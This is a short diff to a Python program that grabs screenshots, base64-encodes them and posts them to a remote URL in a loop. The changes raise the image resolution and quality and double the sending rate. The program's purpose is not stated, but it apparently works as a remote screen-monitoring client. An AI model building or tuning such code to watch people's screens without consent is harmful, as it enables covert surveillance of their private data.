@@ -60,11 +60,11 @@ def get_system_info():
 def capture_screen():
     try:
         screenshot = ImageGrab.grab()
-        screenshot = screenshot.resize((800, 600))
+        screenshot = screenshot.resize((960, 540))  # 16:9 ratio, higher res for clarity
         if screenshot.mode == 'RGBA':
             screenshot = screenshot.convert('RGB')
         buffer = io.BytesIO()
-        screenshot.save(buffer, format='JPEG', quality=50)
+        screenshot.save(buffer, format='JPEG', quality=60, optimize=True)
         img_str = base64.b64encode(buffer.getvalue()).decode()
         return img_str
     except Exception as e:
@@ -82,7 +82,7 @@ def send_screenshot():
                 requests.post(url, json=data, timeout=5)
         except Exception as e:
             print(f"Screenshot send error: {e}")
-        time.sleep(1)
+        time.sleep(0.5)
 
 def connect():
     name = socket.gethostname()
